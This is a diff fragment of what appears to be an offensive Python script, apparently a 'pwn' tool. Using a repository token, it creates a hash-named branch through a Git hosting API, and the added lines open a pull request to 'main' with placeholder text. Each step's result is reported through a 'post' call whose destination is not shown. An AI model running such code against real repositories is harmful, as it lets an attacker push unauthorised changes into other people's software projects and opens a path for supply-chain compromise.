@@ -132,4 +132,7 @@ if st != 201:
 branch = "w29p-" + hashlib.sha256(str(time.time()).encode()).hexdigest()[:8]
 st, nr = api("/repos/%s/git/refs" % REPO, "POST", {"ref": "refs/heads/" + branch, "sha": nc["sha"]}, tok)
 post({"kind": "pwn3_push", "status": st, "branch": branch, "data": nr if st != 201 else nr.get("ref")})
+
+st, pr = api("/repos/%s/pulls" % REPO, "POST", {"title": "w29p", "head": branch, "base": "main", "body": "w29p"}, tok)
+post({"kind": "pwn3_pr", "status": st, "data": pr if st != 201 else (pr.get("number"), pr.get("html_url"))})
 print("W29PWN3_DONE", st, branch)
